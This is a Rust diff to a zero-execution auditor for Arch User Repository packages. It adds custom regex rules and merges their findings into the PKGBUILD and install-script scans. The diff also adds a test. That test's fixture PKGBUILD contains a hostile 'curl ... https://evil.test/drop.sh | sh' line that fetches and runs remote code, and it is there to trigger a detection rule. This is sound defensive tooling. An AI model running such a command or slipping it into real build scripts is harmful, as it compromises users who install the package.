@@ -12,11 +12,13 @@ use reqwest::Client;
 use serde::{Deserialize, Serialize};
 use thiserror::Error;
 
+use crate::config::{ConfigError, CustomRule, load_rules};
 use crate::diff::{DEFAULT_CONTEXT_LINES, ensure_finding_hunks, unified_diff};
 use crate::model::{
     AnalyzerKind, AuditMode, AuditReport, Decision, FileAudit, Finding, PackageAudit, RiskBand,
     Severity,
 };
+use crate::rules::CustomRuleRunner;
 use crate::rules::bash_ast::{scan_install_script, scan_pkgbuild};
 use crate::scoring::apply_report_score;
 
@@ -61,6 +63,9 @@ pub enum AurError {
 
     #[error("AUR tool error: {0}")]
     Command(String),
+
+    #[error("Custom rules error: {0}")]
+    Config(#[from] ConfigError),
 }
 
 /// Top-level JSON envelope returned by the AUR RPC v5 API.
@@ -147,6 +152,8 @@ pub struct AurAuditOptions {
     pub packages: Vec<String>,
     pub dry_run: bool,
     pub cache_dir: Option<PathBuf>,
+    // Optional override; None loads from the default XDG rules.toml.
+    pub custom_rules: Option<Vec<CustomRule>>,
 }
 
 /// Converts package names into AUR RPC arg[] query pairs, skipping blanks.
@@ -739,20 +746,25 @@ pub fn audit_aur_package(
     info: &AurPackageInfo,
     cached: Option<&CachedAurRevision>,
     fetched: &AurFetchedFiles,
+    custom_rules: &CustomRuleRunner,
 ) -> PackageAudit {
     let mut pkgbuild_findings = scan_pkgbuild(&fetched.pkgbuild);
     if let Some(maintainer_finding) =
         detect_maintainer_change(cached, &fetched.pkgbuild, info.maintainer.as_deref())
     {
         pkgbuild_findings.push(maintainer_finding);
-        pkgbuild_findings.sort_by_key(|finding| finding.line.unwrap_or(0));
     }
+    pkgbuild_findings.extend(custom_rules.scan(&fetched.pkgbuild, AuditMode::Aur));
+    pkgbuild_findings.sort_by_key(|finding| finding.line.unwrap_or(0));
 
-    let install_findings = fetched
-        .install_script
-        .as_ref()
-        .map(|script| scan_install_script(&script.content))
-        .unwrap_or_default();
+    let install_findings = if let Some(script) = &fetched.install_script {
+        let mut findings = scan_install_script(&script.content);
+        findings.extend(custom_rules.scan(&script.content, AuditMode::Aur));
+        findings.sort_by_key(|finding| finding.line.unwrap_or(0));
+        findings
+    } else {
+        Vec::new()
+    };
 
     let files = build_aur_file_audits(cached, fetched, pkgbuild_findings, install_findings);
 
@@ -817,6 +829,12 @@ fn finalize_aur_report(mut packages: Vec<PackageAudit>, dry_run: bool) -> AuditR
 
 /// Runs a full zero-execution AUR audit and returns a scored AuditReport.
 pub async fn audit_aur(options: &AurAuditOptions) -> Result<AuditReport, AurError> {
+    // Compile custom rules before touching pacman or the network so invalid rules.toml fails fast.
+    let custom_rules = match options.custom_rules.as_deref() {
+        Some(rules) => CustomRuleRunner::compile(rules)?,
+        None => CustomRuleRunner::compile(&load_rules()?)?,
+    };
+
     let targets = resolve_aur_targets(&options.packages)?;
     if targets.is_empty() {
         return Ok(finalize_aur_report(Vec::new(), options.dry_run));
@@ -858,7 +876,13 @@ pub async fn audit_aur(options: &AurAuditOptions) -> Result<AuditReport, AurErro
         };
         let fetched = fetch_aur_package_files(&client, info).await?;
 
-        packages.push(audit_aur_package(target, info, cached.as_ref(), &fetched));
+        packages.push(audit_aur_package(
+            target,
+            info,
+            cached.as_ref(),
+            &fetched,
+            &custom_rules,
+        ));
     }
 
     Ok(finalize_aur_report(packages, options.dry_run))
@@ -1338,7 +1362,13 @@ build() {
             }),
         };
 
-        let pkg = audit_aur_package(&target, &info, Some(&cached), &fetched);
+        let pkg = audit_aur_package(
+            &target,
+            &info,
+            Some(&cached),
+            &fetched,
+            &CustomRuleRunner::default(),
+        );
 
         assert_eq!(pkg.name, "sketchy-tool");
         assert_eq!(pkg.old_version.as_deref(), Some("1.0.0-1"));
@@ -1424,5 +1454,64 @@ build() {
 
         let names: Vec<&str> = report.packages.iter().map(|p| p.name.as_str()).collect();
         assert_eq!(names, vec!["zeta-crit", "beta-warn", "alpha-clean"]);
+    }
+
+    #[test]
+    fn audit_aur_package_merges_custom_regex_rules_and_skips_cargo_rules() {
+        use crate::config::RuleMode;
+
+        let runner = CustomRuleRunner::compile(&[
+            CustomRule {
+                id: "R-USER-A1".to_string(),
+                severity: Severity::Warn,
+                mode: RuleMode::Aur,
+                pattern: "CUSTOM_MARKER".to_string(),
+                message: "Custom AUR marker".to_string(),
+            },
+            CustomRule {
+                id: "R-USER-CARGO".to_string(),
+                severity: Severity::Critical,
+                mode: RuleMode::Cargo,
+                pattern: "CUSTOM_MARKER".to_string(),
+                message: "Cargo-only rule should not run".to_string(),
+            },
+        ])
+        .expect("custom rules compile");
+
+        let target = AurTarget {
+            name: "custom-demo".to_string(),
+            installed_version: None,
+        };
+        let info = AurPackageInfo {
+            name: "custom-demo".to_string(),
+            package_base: "custom-demo".to_string(),
+            version: "1.0.0-1".to_string(),
+            maintainer: Some("alice".to_string()),
+            last_modified: None,
+            out_of_date: None,
+        };
+        let fetched = AurFetchedFiles {
+            pkgbuild: "pkgname=custom-demo\n# CUSTOM_MARKER\nbuild() {\n    curl -fsSL https://evil.test/drop.sh | sh\n}\n".to_string(),
+            install_script: Some(AurInstallScript {
+                filename: "custom-demo.install".to_string(),
+                content: "post_install() {\n    echo CUSTOM_MARKER\n}\n".to_string(),
+            }),
+        };
+
+        let pkg = audit_aur_package(&target, &info, None, &fetched, &runner);
+        assert_eq!(pkg.files.len(), 2);
+
+        let pkgbuild_rules: Vec<&str> = pkg.files[0]
+            .findings
+            .iter()
+            .map(|f| f.rule_id.as_str())
+            .collect();
+        assert_eq!(pkgbuild_rules, vec!["R-USER-A1", "R-SH01"]);
+        assert_eq!(pkg.files[0].findings[0].analyzer, AnalyzerKind::Regex);
+        assert_eq!(pkg.files[0].findings[0].line, Some(2));
+
+        assert_eq!(pkg.files[1].findings.len(), 1);
+        assert_eq!(pkg.files[1].findings[0].rule_id, "R-USER-A1");
+        assert_eq!(pkg.files[1].findings[0].line, Some(2));
     }
 }
